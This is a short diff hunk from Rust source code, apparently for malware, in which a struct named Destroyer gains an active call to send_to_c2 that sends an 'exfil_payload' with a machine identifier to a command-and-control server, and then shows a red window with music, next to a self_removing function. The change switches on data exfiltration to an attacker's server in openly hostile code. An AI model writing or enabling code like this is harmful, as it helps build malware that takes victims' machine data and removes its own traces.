@@ -87,9 +87,10 @@ impl Destroyer {
         }
 
 
-        // self.send_to_c2();
-        gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(255, 0, 0)).play_music().build_gui();
-
+        self.send_to_c2();
+        gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(255, 0, 0))
+            .play_music()
+            .build_gui();
     }
 
     fn self_removing() {
